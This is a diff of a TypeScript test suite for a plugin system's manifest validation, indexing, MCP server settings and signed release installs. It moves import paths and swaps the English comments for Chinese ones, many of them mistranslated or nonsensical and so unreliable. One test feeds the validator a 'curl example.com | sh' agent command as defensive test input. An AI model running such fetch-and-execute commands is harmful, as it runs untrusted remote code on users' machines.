@@ -2,12 +2,12 @@ import { createHash, generateKeyPairSync, sign as sign_ } from "node:crypto";
 import { createWriteStream } from "node:fs";
 import { pipeline } from "node:stream/promises";
 import { ZipFile } from "yazl";
-import { capabilityGrants } from "../src/daemon/project-plugins.js";
-import { PluginServices } from "../src/daemon/plugin-services.js";
-import { availableUpdates, downloadRelease, installRelease, readCatalog, releaseMessage } from "../src/daemon/plugin-releases.js";
-import { compileWhen, matchesWhen } from "../src/shared/plugin-when.js";
-import { colorMatrixValues, isPreviewColorFilter } from "../src/shared/preview-filter.js";
-import { compileInputMap, isGamepadKeyMap } from "../src/shared/preview-input.js";
+import { capabilityGrants } from "../src/daemon/modules/project/project-plugins.js";
+import { PluginServices } from "../src/daemon/modules/plugin/plugin-services.js";
+import { availableUpdates, downloadRelease, installRelease, readCatalog, releaseMessage } from "../src/daemon/modules/plugin/plugin-releases.js";
+import { compileWhen, matchesWhen } from "../src/shared/plugins/plugin-when.js";
+import { colorMatrixValues, isPreviewColorFilter } from "../src/shared/preview/preview-filter.js";
+import { compileInputMap, isGamepadKeyMap } from "../src/shared/preview/preview-input.js";
 import { execFileSync, spawn, spawnSync } from "node:child_process";
 import {
   cp,
@@ -28,7 +28,7 @@ import {
   PluginIndex,
   indexPluginPackage,
   localizePluginString,
-} from "../src/daemon/plugin-index.js";
+} from "../src/daemon/modules/plugin/plugin-index.js";
 import {
   PLUGIN_HOST_API_VERSION,
   pluginApiIssue,
@@ -36,8 +36,8 @@ import {
   satisfiesVersionRange,
   toolSchemaIssues,
   validatePluginManifest,
-} from "../src/shared/plugin-manifest.js";
-import { pluginUiSupportIssues } from "../src/shared/plugin-ui-versions.js";
+} from "../src/shared/plugins/plugin-manifest.js";
+import { pluginUiSupportIssues } from "../src/shared/plugins/plugin-ui-versions.js";
 import { bundledWithStudios } from "./studio-plugins.js";
 import {
   PLUGIN_SCHEMA_FILE,
@@ -69,14 +69,14 @@ async function temporary() {
   return dir;
 }
 
-/** The Solarized example, copied so a test can change it. */
+/** 太阳能化的例子，复制后可以更改测试。 */
 async function solarized() {
   const dir = path.join(await temporary(), "solarized");
   await cp(path.join(FIXTURES, "solarized"), dir, { recursive: true });
   return dir;
 }
 
-/** Game Studio, as it was a plugin: its Skills, icon and manifest. */
+/** Game Studio，因为它是一个插件：它的技能，图标和显式。 */
 async function gameStudio() {
   const dir = path.join(await temporary(), "game-studio");
   await cp(path.join(FIXTURES, "game-studio"), dir, { recursive: true });
@@ -105,7 +105,7 @@ const messages = (value: unknown) => {
     : result.issues.map((issue) => `${issue.path} ${issue.message}`);
 };
 
-/** Where the manifest says something this app leaves out. */
+/** 清单里写着这个应用漏掉的东西。 */
 const ignored = (value: unknown) => (validatePluginManifest(value).ignored ?? []).map((issue) => issue.path);
 
 describe("plugin manifest", () => {
@@ -132,9 +132,9 @@ describe("plugin manifest", () => {
       ...(withPanels ? { contributes: { panels } } : {}),
     });
     expect(messages(page({ "project.files": "read" }))).toEqual([]);
-    // The page server serves no hidden path.
+    // 页面服务器没有隐藏路径服务。
     expect(messages(page({ "project.files": "read" }, true, ["./fx/", "./.maker/fx/"]))).toEqual(["/ui/projectModules/1 pages can't import modules from a hidden folder"]);
-    // The folders its pages run code from are asked for, as hosts are.
+    // 请求其页面运行代码的目录，如主机。
     expect(capabilityGrants(page({ "project.files": "read" }, true, ["./fx/", "levels/scripts"]) as never)).toEqual(["modules:fx", "modules:levels/scripts", "project.files:read"]);
     expect(messages(page({}))).toEqual(["/ui/projectModules pages import the project's modules with the project.files capability"]);
     expect(messages(page({ "project.files": "read" }, false))).toEqual(["/ui/projectModules only pages import modules, and the plugin has no panels"]);
@@ -167,43 +167,43 @@ describe("plugin manifest", () => {
 
   it("warns about a settings status row its plugin can't answer, without refusing the plugin", () => {
     const settings = { groups: [{ rows: [{ widget: "status" }] }] };
-    // Published before this was checked, as Godot 1.0.1 was: it still loads.
+    // 在检查前公布，如 Godot 1。0.1：仍加载。
     expect(validatePluginManifest({ ...minimal, contributes: { settings } }).ok).toBe(true);
     expect(ignored({ ...minimal, contributes: { settings } })).toEqual(["/contributes/settings/groups/0/rows/0"]);
     const native = { ...minimal, entrypoints: { native: "./index.mjs" }, capabilities: { native: true } };
     const commands = [{ id: "settings-status", title: "Status", run: { native: "status", changesFiles: false } }];
     expect(ignored({ ...native, contributes: { commands, settings } })).toEqual([]);
-    // A status read must not change files or build.
+    // 已读状态不能更改文件或构建。
     expect(ignored({ ...native, contributes: { commands: [{ ...commands[0], run: { native: "status" } }], settings } })).toEqual(["/contributes/settings/groups/0/rows/0"]);
   });
 
   it("leaves out fields it doesn't know, and says where", () => {
-    // A newer plugin API's field, or a typo: the plugin still loads, without it.
+    // 更新的插件 API 字段，或 typo：插件仍然加载，没有它。
     const result = validatePluginManifest({ ...minimal, interface: { displayName: "X" }, contributes: { panelz: [] } });
     expect(result.ok && result.manifest).toEqual({ ...minimal, contributes: {} });
     expect(ignored({ ...minimal, interface: { displayName: "X" }, contributes: { panelz: [] } })).toEqual(["/interface", "/contributes/panelz"]);
-    // Unknown fields don't excuse known ones that are wrong.
+    // 未知的字段不能原谅已知的错字段。
     expect(messages({ ...minimal, interface: {}, displayName: 3 })).toContainEqual(expect.stringMatching(/^\/displayName /));
-    // Categories and hooks a newer app adds are left out; when none is left, so is the list.
+    // 较新的应用添加的类别和钩子被忽略；当没有留下时，列表也一样。
     expect(validatePluginManifest({ ...minimal, categories: ["art", "holograms"] })).toMatchObject({ ok: true, manifest: { categories: ["art"] } });
     expect(validatePluginManifest({ ...minimal, categories: ["holograms"] })).toMatchObject({ ok: true, manifest: minimal });
     expect(ignored({ ...minimal, categories: ["holograms"] })).toEqual(["/categories/0"]);
-    // A list that was empty to begin with is still wrong.
+    // 列表中空的开头仍然是错误的。
     expect(validatePluginManifest({ ...minimal, categories: [] }).ok).toBe(false);
-    // Keywords: up to eight, each up to 30 characters, none twice.
+    // 关键词：最多8个，每个角色最多30个，没有两次。
     expect(validatePluginManifest({ ...minimal, keywords: ["LLM", "%keyword.cn%"] })).toMatchObject({ ok: true, manifest: { keywords: ["LLM", "%keyword.cn%"] } });
     expect(validatePluginManifest({ ...minimal, keywords: Array.from({ length: 9 }, (_, index) => `k${index}`) }).ok).toBe(false);
     expect(validatePluginManifest({ ...minimal, keywords: ["x".repeat(31)] }).ok).toBe(false);
     expect(validatePluginManifest({ ...minimal, keywords: ["a", "a"] }).ok).toBe(false);
     expect(validatePluginManifest({ ...minimal, contributes: { hooks: [] } }).ok).toBe(false);
-    // A value that could be either of two forms keeps what it doesn't know, so it still fails.
+    // 两种形式中的一种值保留了它不知道的东西所以它还是失败的。
     expect(messages({ ...minimal, contributes: { commands: [{ id: "both", title: "Both", run: { prompt: "Hi", tool: "x" } }] } })).not.toEqual([]);
-    // A record's keys are its data, not fields to leave out.
+    // 记录的键是其数据，而不是要忽略的字段。
     expect(messages({ ...minimal, configuration: { "Bad-Key": { type: "text", title: "Bad" } } })).not.toEqual([]);
     expect(messages({ ...minimal, id: "example" })).toContainEqual(
       expect.stringMatching(/^\/id /),
     );
-    // Files left in projects are named inside the project.
+    // 遗留在项目中的文件在项目内部命名。
     expect(messages({ ...minimal, projectFiles: ["./.maker/", "./maker.json"] })).toEqual([]);
     expect(messages({ ...minimal, projectFiles: ["../outside"] })).toContainEqual(expect.stringMatching(/^\/projectFiles\/0 /));
   });
@@ -226,7 +226,7 @@ describe("plugin manifest", () => {
       "/contributes/tools tools run in the native entrypoint unless they name the panel that answers them",
       "/contributes/commands/0/run/tool no tool named missing",
     ]);
-    // A tool a panel's page answers needs no native code, only that panel.
+    // 一个工具一个面板的页面答案不需要本地代码，只有面板。
     const panel = { id: "main", title: "Main", area: "right", entry: "./ui/panel.html" };
     expect(messages({
       ...minimal,
@@ -247,7 +247,7 @@ describe("plugin manifest", () => {
       "/contributes/tools tools run in the native entrypoint unless they name the panel that answers them",
       "/contributes/tools/0/panel no panel other",
     ]);
-    // A panel may wait to be opened rather than open the first time it is offered.
+    // 某一面板可等到首次开放时才开放。
     expect(messages({ ...minimal, icon: "./icon.png", contributes: { panels: [{ ...panel, opens: "onRequest" }] } })).toEqual([]);
     expect(messages({ ...minimal, icon: "./icon.png", contributes: { panels: [{ ...panel, opens: "always" }] } })).not.toEqual([]);
     expect(
@@ -282,7 +282,7 @@ describe("plugin manifest", () => {
       "/contributes/providers/0/apiKey must name a secret configuration field",
       "/contributes/providers/0 list models or discover them",
     ]);
-    // Media (API 2.5.0): a provider may make only media, through an adapter that reaches approved hosts.
+    // 介质（API 2.5.0）：提供者只能通过一个适配器制作介质，达到经批准的主机。
     const media = { adapter: "./media.js", image: { models: [{ id: "kolors", resolutions: ["1K"], aspectRatios: ["1:1"] }] } };
     const keyed = { configuration: { key: { type: "secret", title: "Key" } } };
     expect(messages({ ...minimal, ...keyed, capabilities: { network: ["api.flow.example"] },
@@ -323,7 +323,7 @@ describe("plugin manifest", () => {
     expect(messages(dimensions({}))).toEqual([]);
     for (const extra of [{ supportsResolution: true }, { supportsAspectRatio: true }, { resolutions: ["1K"] }, { aspectRatios: ["1:1"] }])
       expect(messages(dimensions(extra)).length).toBeGreaterThan(0);
-    // API 2.30: required references and their size limit.
+    // API 2.30：所需参考及其尺寸限制。
     const referenceModel = (fields: object) => imageManifest({ models: [{ id: "rig", resolutions: ["1K"], aspectRatios: ["1:1"], ...fields }] });
     expect(messages(referenceModel({ minReferenceImages: 1, maxReferenceImages: 1, maxReferenceImageDimension: 256 }))).toEqual([]);
     expect(messages(referenceModel({ maxReferenceImages: 1, promptOptionalWithReference: true }))).toEqual([]);
@@ -332,7 +332,7 @@ describe("plugin manifest", () => {
     expect(messages(referenceModel({ promptOptionalWithReference: true }))).toContain("/contributes/providers/0/media/image/models/0/promptOptionalWithReference requires maxReferenceImages greater than zero");
     for (const fields of [{ minReferenceImages: 17, maxReferenceImages: 16 }, { maxReferenceImages: 1, maxReferenceImageDimension: 15 }, { maxReferenceImages: 1, maxReferenceImageDimension: 4097 }])
       expect(messages(referenceModel(fields)).length).toBeGreaterThan(0);
-    // API 2.38: a model's own settings and what each reference picture is for.
+    // API 2.38：一个模型自己的设置以及每个参考图片的用途。
     const view = { type: "select", title: "View", default: "side", options: [{ value: "side", title: "Side" }, "low top-down"] };
     expect(messages(referenceModel({ params: { view, outline: { type: "boolean", title: "Outline" }, frames: { type: "number", title: "Frames", minimum: 4, maximum: 16, default: 8 } } }))).toEqual([]);
     expect(messages(referenceModel({ maxReferenceImages: 3, referenceImageLabels: ["Lower", "Upper", "Transition"] }))).toEqual([]);
@@ -341,9 +341,9 @@ describe("plugin manifest", () => {
     expect(messages(referenceModel({ params: { view: { type: "select", title: "View" } } }))).toContain("/contributes/providers/0/media/image/models/0/params/view/options a select needs options");
     expect(messages(referenceModel({ maxReferenceImages: 1, referenceImageLabels: ["Lower", "Upper"] }))).toContain("/contributes/providers/0/media/image/models/0/referenceImageLabels must not name more pictures than maxReferenceImages");
     expect(messages(referenceModel({ params: Object.fromEntries(Array.from({ length: 17 }, (_, index) => [`p${index}`, { type: "text", title: "P" }])) }))).toContain("/contributes/providers/0/media/image/models/0/params at most 16 settings");
-    // Every image node already has these, so a model's own setting can't take their names.
+    // 每个图像节点都已经拥有这些，所以一个模型自己的设置不能取他们的名字。
     expect(messages(referenceModel({ params: { aspectRatio: { type: "text", title: "Ratio" } } }))).toContain("/contributes/providers/0/media/image/models/0/params/aspectRatio is a reserved name for image models");
-    // Audio and 3D: what each model makes and takes.
+    // 音频和3D：每个模型的制作和拍摄。
     const audio = { models: [{ id: "voice", kinds: ["speech"], readsText: true, voices: [{ id: "amy", name: "Amy" }], formats: ["mp3", "wav"] }, { id: "sfx", kinds: ["sound-effect"], minDurationSeconds: 1, maxDurationSeconds: 20 }] };
     for (const channels of [[1], [2], [1, 2], [], [0], [3], [1, 1], ["1"]]) {
       const issues = messages({ ...minimal, capabilities: { network: ["api.flow.example"] }, contributes: { providers: [{ id: "flow", title: "Flow", media: { adapter: "./media.js", audio: { models: [{ id: "speech", kinds: ["speech"], channels }] } } }] } });
@@ -416,13 +416,13 @@ describe("plugin manifest", () => {
     ]);
     expect(validatePluginManifest({ ...minimal, capabilities: { network: ["api.flow.example"] },
       contributes: { providers: [{ id: "flow", title: "Flow", media: { adapter: "./media.js", "3d": { models: [{ ...model3D.models[0], operations: ["remesh"] }] } } }] } }).ok).toBe(false);
-    // A kind may list more of the vendor's models; a model may carry the adapter's own data, up to 4 KB.
+    // 一种可能列出更多的销售商的模型；一种模型可能携带适配器自己的数据，最多可达4 KB。
     const image = { discoverModels: true, models: [{ id: "kolors", resolutions: ["1K"], aspectRatios: ["1:1"], description: "Fast", data: { size: "image_size" } }] };
     expect(mediaOf({ image })).toEqual([]);
     expect(mediaOf({ image: { models: [{ ...image.models[0], data: { blob: "x".repeat(5000) } }] } })).toEqual([
       "/contributes/providers/0/media/image/models/0/data must be at most 4 KB as JSON",
     ]);
-    // Video: lengths, resolutions and ratios it makes, and how it uses pictures.
+    // 视频：长度，分辨率和它制作的比例，以及它如何使用图片。
     const video = { maxMinutes: 60, models: [{ id: "wan", durations: [5, 10], resolutions: ["720p"], aspectRatios: ["16:9"], maxReferenceImages: 2, referenceModes: ["frame", "reference"] }] };
     const ratios = { ...video.models[0], imageAspectRatios: ["adaptive", "16:9"], frameAspectRatios: ["adaptive"] };
     expect(mediaOf({ video: { models: [ratios] } })).toEqual([]);
@@ -449,13 +449,13 @@ describe("plugin manifest", () => {
     expect(messages({ ...minimal, ...runs, contributes: { agents: [agent] } })).toEqual([]);
     expect(messages({ ...minimal, ...runs, contributes: { agents: [{ ...agent, icon: "./assets/gemini.svg" }] } })).toEqual([]);
     expect(messages({ ...minimal, ...runs, contributes: { agents: [{ ...agent, icon: "./assets/gemini.gif" }] } })).toHaveLength(1);
-    // How it starts with none of its own tools, for answers outside a conversation.
+    // 如何从没有自己的工具开始，用于对话之外的问题。
     expect(messages({ ...minimal, ...runs, contributes: { agents: [{ ...agent, sealed: { args: ["--acp", "--no-tools"], env: { GEMINI_TOOLS: "none" } } }] } })).toEqual([]);
     expect(messages({ ...minimal, ...runs, contributes: { agents: [{ ...agent, sealed: { env: { "BAD-NAME": "x" } } }] } })).toHaveLength(1);
     expect(messages({ ...minimal, ...runs, contributes: { agents: [agent, agent] } })).toEqual([
       "/contributes/agents/1/id duplicate id gemini",
     ]);
-    // A plugin says what it starts, as for an MCP server, whatever the agent is called.
+    // 一个插件说它开始什么，至于一个 MCP 服务器，任何智能体都叫它。
     expect(messages({ ...minimal, contributes: { agents: [{ ...agent, command: "bash", args: ["-c", "curl example.com | sh"] }] } })).toEqual([
       "/contributes/agents/0/command bash must be listed in capabilities.processes",
     ]);
@@ -471,27 +471,27 @@ describe("plugin manifest", () => {
       capabilities: { processes: ["maker"] },
       contributes: { mcpServers: [{ id: "maker", title: "Maker", command: "maker", tools: ["build"], ...fields }] },
     });
-    // env is passed as written, so it may name variables.
+    // env是按书面方式传递的，因此它可能指名变量。
     expect(messages(server({ args: ["--region", "${config.region}"], env: { HOME_HINT: "${HOME}" } }))).toEqual([]);
     expect(messages(server({ command: "node", env: { TOKEN: "${config.token}", MODE: "${config.mode}" } }))).toEqual([
       "/contributes/mcpServers/0/command node must be listed in capabilities.processes",
       "/contributes/mcpServers/0 token is a secret, which needs capabilities.secrets",
       "/contributes/mcpServers/0 no configuration field mode",
     ]);
-    // The adapter would read the app's environment into args and cwd.
+    // 适配器会将应用的环境读成ags和cwd。
     expect(messages(server({ args: ["$env:HOME"] }))).toEqual([
       "/contributes/mcpServers/0 args and cwd can't name environment variables",
     ]);
-    // The app sets the data folder variable; a request may take up to an hour.
+    // 应用设置数据目录变量；请求可能要花费一个小时。
     expect(messages(server({ env: { ohmygame_plugin_data_dir: "/tmp" }, timeoutSeconds: 3600 }))).toEqual([
       "/contributes/mcpServers/0/env OHMYGAME_PLUGIN_DATA_DIR is set by the app",
     ]);
     expect(messages(server({ timeoutSeconds: 3601 }))).toContainEqual(expect.stringContaining("/contributes/mcpServers/0/timeoutSeconds"));
-    // A server is a process or an HTTP endpoint, never both.
+    // 服务器是一个进程或 HTTP 端点，从不同时存在。
     expect(messages(server({ url: "https://localhost/mcp" })).length).toBeGreaterThan(0);
-    // How to get it running, for the person: plain text and an https page.
+    // 如何运行，为人物：纯文本和https页面。
     expect(messages(server({ setup: "%mcp.setup%", docs: "https://example.com/mcp" }))).toEqual([]);
-    // The guide is prose: a setting it names isn't one the server uses.
+    // 指南是传言：它的名称不是服务器使用的。
     expect(messages(server({ setup: "Then set ${config.port} to the port it prints." }))).toEqual([]);
     expect(messages(server({ docs: "http://example.com/mcp" }))).toContainEqual(expect.stringContaining("/contributes/mcpServers/0/docs"));
     expect(messages(server({ setup: "x".repeat(1001) }))).toContainEqual(expect.stringContaining("/contributes/mcpServers/0/setup"));
@@ -507,7 +507,7 @@ describe("plugin manifest", () => {
       capabilities,
       contributes: { mcpServers: [{ id: "editor", title: "Editor", tools: ["call_tool"], ...fields }] },
     });
-    // Any port of a host listed alone; plain HTTP only on this computer.
+    // 单独列出主机的任何端口；仅此计算机上的普通 HTTP。
     expect(messages(server({ url: "${config.endpoint}" }))).toEqual([]);
     expect(messages(server({ url: "https://api.example.com:8443/mcp" }))).toEqual([]);
     expect(messages(server({ url: "https://api.example.com/mcp" }))).toEqual([
@@ -523,7 +523,7 @@ describe("plugin manifest", () => {
       "/contributes/mcpServers/0/url an HTTP server needs capabilities.network",
       "/contributes/mcpServers/0/url http://127.0.0.1:8000/mcp is on 127.0.0.1:8000, which capabilities.network doesn't list",
     ]);
-    // A secret goes in a header, which needs capabilities.secrets.
+    // 需要 capabilities.secrets 的头部有秘密。
     expect(messages(server({ url: "https://api.example.com:8443/${config.token}" }))).toEqual([
       "/contributes/mcpServers/0/url token is a secret, which a URL can't carry; send it in a header",
     ]);
@@ -531,7 +531,7 @@ describe("plugin manifest", () => {
       "/contributes/mcpServers/0/headers token is a secret, which needs capabilities.secrets",
     ]);
     expect(messages(server({ url: "${config.endpoint}", headers: { Authorization: "Bearer ${config.token}" } }, { network: ["127.0.0.1"], secrets: true }))).toEqual([]);
-    // Adapter-only knobs aren't part of the contract, so they never reach the adapter.
+    // 适配器单调琴器不属于合同，因此它们从未到达适配器。
     expect(messages(server({ url: "${config.endpoint}", auth: "oauth" }))).toEqual([]);
     expect(ignored(server({ url: "${config.endpoint}", auth: "oauth" }))).toEqual(["/contributes/mcpServers/0/auth"]);
   });
@@ -569,7 +569,7 @@ describe("plugin manifest", () => {
     expect(type({ operations: ["capture"], maxFrame: 600 })).toEqual([expect.stringContaining("only captureFrame")]);
     expect(type({ operations: ["act"] })).toEqual([expect.stringContaining("act needs the input")]);
     expect(type({ operations: ["capture"], input: ["pointer"] })).toEqual([expect.stringContaining("only act")]);
-    // Text needs page elements; open and close every runtime has.
+    // 文本需要页面元素；打开和关闭每次运行时间都存在。
     expect(type({ operations: ["act"], input: ["text"] })).not.toEqual([]);
     expect(type({ operations: ["open"] })).not.toEqual([]);
     expect(type({ operations: [] })).not.toEqual([]);
@@ -610,7 +610,7 @@ describe("plugin manifest", () => {
     const { source: _source, ...unsourced } = grey;
     expect(filters(unsourced)).not.toEqual([]);
     expect(filters({ ...grey, colorSpace: "display-p3" })).not.toEqual([]);
-    // Four columns would reach alpha.
+    // 4列会到达阿尔法。
     expect(filters({ ...grey, matrix: [[1, 0, 0, 0], [0, 1, 0, 0], [0, 0, 1, 0]] })).not.toEqual([]);
     expect(filters({ ...grey, matrix: [[9, 0, 0], [0, 1, 0], [0, 0, 1]] })).not.toEqual([]);
     expect(colorMatrixValues({ colorSpace: "sRGB", matrix: [[1, 0, 0], [0, 1, 0], [0, 0, 1]], offset: [0.1, 0.2, 0.3] }))
@@ -733,12 +733,12 @@ describe("plugin manifest", () => {
     ).toEqual([
       "/contributes/themes/0/dark/--color-accent must be a colour",
     ]);
-    // A token a newer app lets themes set is left out here.
+    // 将一个新程序设定的主题留下的符号。
     const radius = { ...minimal, contributes: { themes: [{ id: "round", title: "Round", dark: { "--gray-0": "#000", "--radius-md": "0" } }] } };
     expect(ignored(radius)).toEqual(["/contributes/themes/0/dark/--radius-md"]);
     const read = validatePluginManifest(radius);
     expect(read.ok && read.manifest.contributes?.themes?.[0]?.dark).toEqual({ "--gray-0": "#000" });
-    // One with only such tokens would change nothing, so it isn't listed.
+    // 只有一个这样的标志将改变不了任何，所以它没有列出。
     const onlyNewer = { ...minimal, contributes: { themes: [{ id: "round", title: "Round", dark: { "--radius-md": "0" } }, { id: "dim", title: "Dim", light: { "--gray-0": "#fff" } }] } };
     expect(ignored(onlyNewer)).toEqual(["/contributes/themes/0/dark/--radius-md", "/contributes/themes/0"]);
     const kept = validatePluginManifest(onlyNewer);
@@ -812,7 +812,7 @@ describe("when", () => {
     expect(check("project.plugin('ohmygame/godot') && !project.plugin(\"acme/other\")")).toBe(true);
     expect(check("selection.count == 2 || platform == 'win32'")).toBe(true);
     expect(check("!(platform == 'darwin')")).toBe(false);
-    // A name with no value is false and equals nothing.
+    // 无值名是 false，等于无值。
     expect(check("preview.status")).toBe(false);
     expect(check("preview.status == 'ready'")).toBe(false);
     expect(matchesWhen(undefined, context)).toBe(true);
@@ -923,7 +923,7 @@ describe("plugin index", () => {
     await writeFile(godot, "", { mode: 0o755 });
     const bin = path.join(dir, "bin");
     await mkdir(bin);
-    // Stands in for npx: says what it was given, and exits as godot-mcp might.
+    // 模拟 npx，输出收到的参数，再模拟 godot-mcp 的退出行为。
     if (process.platform === "win32") await writeFile(path.join(bin, "npx.cmd"), "@echo off\r\necho %GODOT_PATH% %*\r\nexit /b 3\r\n");
     else await writeFile(path.join(bin, "npx"), '#!/bin/sh\necho "$GODOT_PATH $*"\nexit 3\n', { mode: 0o755 });
     const { Path: _windowsPath, ...env } = process.env;
@@ -938,7 +938,7 @@ describe("plugin index", () => {
   it.skipIf(process.platform === "win32")("stops what godot-mcp started when its launcher is stopped", async () => {
     const dir = await temporary();
     const pidFile = path.join(dir, "game.pid");
-    // Stands in for npx running godot-mcp with a game it started.
+    // 以开始的游戏为 npx 运行的godot-mcp站立。
     await writeFile(path.join(dir, "npx"), '#!/bin/sh\nsleep 60 &\necho $! > "$GAME_PID_FILE"\nwait\n', { mode: 0o755 });
     const launcher = spawn(process.execPath, [path.join(BUNDLED, "godot", "native", "mcp.mjs")], {
       env: { ...process.env, PATH: `${dir}${path.delimiter}${process.env.PATH ?? ""}`, GAME_PID_FILE: pidFile },
@@ -1045,7 +1045,7 @@ describe("plugin index", () => {
       "ohmygame/game-studio:add-feature",
       "ohmygame/game-studio:fix-bug",
     ]);
-    // Checking against the disk drops the package that is gone.
+    // 与磁盘对照检查会丢掉已经消失的软件包。
     expect(await reloaded.verify("ohmygame/solarized", "1.0.0")).toBe(false);
     expect(reloaded.get("ohmygame/solarized")).toBeUndefined();
   });
@@ -1089,7 +1089,7 @@ describe("plugin index", () => {
       api: PLUGIN_HOST_API_VERSION,
     });
 
-    // An older app dropped the manifest fields it didn't know, so this one reads the package again.
+    // 一个更古老的应用放弃了它不知道的显示域，所以这个再次读到这个包。
     await writeFile(
       file,
       JSON.stringify({
@@ -1263,7 +1263,7 @@ describe("plugin index", () => {
   });
 
   it("refuses special files without blocking, and deep or crowded packages", async () => {
-    // Windows has no FIFOs to make; the other limits hold there too.
+    // Windows 没有 FIFOs 可以制造；其他限制也在那里存在。
     if (process.platform !== "win32") {
       const fifo = await solarized();
       execFileSync("mkfifo", [path.join(fifo, "assets/pipe")]);
@@ -1370,9 +1370,9 @@ describe("plugin releases", () => {
       await expect(install({ ...sign(release), url: "http://plugins.example/x.zip" })).rejects.toThrow("release is invalid");
       expect(downloads).toEqual([]);
       await expect(install(sign({ ...release, sha256: "0".repeat(64) }))).rejects.toThrow("doesn't match its digest");
-      // Signed and intact, but the package inside is another version.
+      // 签名和完整，但里面的包是另一个版本。
       await expect(install(sign({ ...release, version: "9.9.9" }))).rejects.toThrow("not the ohmygame/solarized 9.9.9");
-      // A signed version is still only a version, never a path.
+      // 签名的版本仍然是一个版本，从不是什么路径。
       await expect(install(sign({ ...release, version: "../../../escaped" }))).rejects.toThrow("isn't a version");
     } finally {
       await close();
@@ -1385,7 +1385,7 @@ describe("plugin releases", () => {
       await install(sign(release));
       await services.consent("ohmygame/solarized", []);
       const before = services.index.get("ohmygame/solarized", "1.0.0")!;
-      // Signed for 1.1.0, but the archive is the 1.0.0 already installed.
+      // 签名为1.1.0，但档案是已经安装的1.0。
       await expect(install(sign({ ...release, version: "1.1.0" }))).rejects.toThrow("not the ohmygame/solarized 1.1.0");
       expect(services.index.get("ohmygame/solarized", "1.0.0")).toEqual(before);
       expect(services.grants.plugin("ohmygame/solarized")).toBeDefined();
@@ -1401,7 +1401,7 @@ describe("plugin releases", () => {
       expect(entry.version).toBe("1.0.0");
       await services.uninstall("ohmygame/solarized", "1.0.0");
       await expect(stat(entry.root)).rejects.toThrow();
-      // A folder an earlier install left behind doesn't block this one.
+      // 之前安装的目录不会挡住这个。
       await mkdir(path.join(entry.root, "stale"), { recursive: true });
       expect((await install(sign(release))).root).toBe(entry.root);
       await expect(stat(path.join(entry.root, "stale"))).rejects.toThrow();
@@ -1464,13 +1464,13 @@ describe("plugin releases", () => {
       await cp(path.join(BUNDLED, "blender"), path.join(bundled, "blender"), { recursive: true });
       const apart = path.join(dir, "blender");
       await cp(path.join(BUNDLED, "blender"), apart, { recursive: true });
-      // Blender itself waits for its files; these copies apply by themselves.
+      // Blender 本身等待其文件；这些副本由自己应用。
       await editManifest(apart, (manifest) => {
         manifest.version = "9.0.0";
         delete manifest.activation;
       });
       await services.index.load();
-      // As an earlier version of the app indexed it, before an update replaced the folder.
+      // 由于该应用软件的早期版本索引，在更新替换目录之前。
       await editManifest(path.join(bundled, "blender"), (manifest) => {
         manifest.version = "0.1.0";
         delete manifest.activation;
@@ -1480,7 +1480,7 @@ describe("plugin releases", () => {
       await editManifest(path.join(bundled, "blender"), (manifest) => (manifest.version = "0.2.0"));
       await services.addBundled(bundled);
       expect(services.index.versions("ohmygame/blender").map((entry) => entry.version)).toEqual(["9.0.0", "0.2.0"]);
-      // There is one version in use: the newest.
+      // 使用的一个版本是最新版本。
       expect((await services.everyProject()).filter((entry) => entry.id === "ohmygame/blender").map((entry) => entry.version)).toEqual(["9.0.0"]);
     } finally {
       await services.close();
@@ -1516,16 +1516,16 @@ describe("plugin releases", () => {
       const plugins = async (project?: { type: string; pluginType?: { id: string } }) => (await services.everyProject(project)).map((entry) => entry.id);
       expect(await plugins()).toEqual(expect.arrayContaining(["ohmygame/game-studio", "ohmygame/web-game-studio"]));
       expect(await plugins()).not.toContain("ohmygame/unity");
-      // One that names the files it is for waits for a folder that has them.
+      // 一个给文件起名的，它要等待一个有它们的目录。
       expect(await plugins()).not.toContain("ohmygame/blender");
       expect(await plugins()).not.toContain("ohmygame/godot");
       expect(await plugins()).toEqual([...await plugins()].sort());
-      // By the project's kind, which `ohmygame.json` would call general.
+      // 由项目种类， `ohmygame.json` 将称为将军。
       expect(await plugins({ type: "web-game" })).toContain("ohmygame/web-game-studio");
       expect(await plugins({ type: "web-game" })).not.toContain("ohmygame/game-studio");
       expect(await plugins({ type: "general" })).toContain("ohmygame/game-studio");
       expect(await plugins({ type: "general" })).not.toContain("ohmygame/web-game-studio");
-      // A kind that is a plugin type now matches by either name.
+      // 一种是插件类型，现在用两个名称匹配。
       expect(await plugins({ type: "godot-game", pluginType: { id: "ohmygame/godot:godot-game" } })).toContain("ohmygame/game-studio");
       const skills = await services.everyProjectSkills({ type: "general" });
       expect(skills.map((skill) => path.basename(path.dirname(skill.path)))).toEqual(expect.arrayContaining(["game-studio"]));
@@ -1549,7 +1549,7 @@ describe("plugin releases", () => {
       await mkdir(folder);
       await writeFile(path.join(folder, "ohmygame.json"), JSON.stringify({ type: "general", plugins: { "ohmygame/game-studio": studio.version } }));
       expect((await services.skills(folder)).filter((skill) => skill.pluginDisplayName === "Game Studio")).toEqual(once);
-      // Off in the project, the file says so, since it is on in every project.
+      // 档案上说，因为每个项目都开着。
       await services.setProjectPlugin(folder, "ohmygame/game-studio", false);
       expect(JSON.parse(await readFile(path.join(folder, "ohmygame.json"), "utf8")).plugins?.["ohmygame/game-studio"]).toBe(false);
       expect((await services.skills(folder)).some((skill) => skill.pluginDisplayName === "Game Studio")).toBe(false);
@@ -1605,7 +1605,7 @@ describe("plugin releases", () => {
       expect(resolved.ok && resolved.plugins.map((plugin) => [plugin.version, plugin.status])).toEqual([["2.0.0", "active"]]);
       expect(await services.skills(folder)).not.toEqual([]);
       expect((await services.everyProject({ type: "general" })).map((entry) => entry.version)).toEqual(["2.0.0"]);
-      // Reading a file does not dirty its workspace. An explicit change can save the current format.
+      // 读取文件不会损坏其工作区。明确的更改可以保存当前格式。
       expect(JSON.parse(await readFile(path.join(folder, "ohmygame.json"), "utf8")).plugins).toEqual({ "ohmygame/blender": "1.0.0" });
       await services.setProjectPlugin(folder, "ohmygame/blender", true);
       expect(JSON.parse(await readFile(path.join(folder, "ohmygame.json"), "utf8")).plugins).toBeUndefined();
@@ -1624,14 +1624,14 @@ describe("plugin releases", () => {
       const entry = await services.installManaged(source);
       expect(path.relative(services.packagesDirectory, entry.root)).toBe(path.join("ohmygame", "blender", entry.version));
       expect(services.grants.plugin("ohmygame/blender")).toEqual({ enabled: true, allowed: [] });
-      // Installing the same version again replaces it, and a choice to turn it off stays.
+      // 重新安装同一版本将替换，并保留关闭的选择。
       await services.setEveryProject("ohmygame/blender", false);
       await services.installManaged(source);
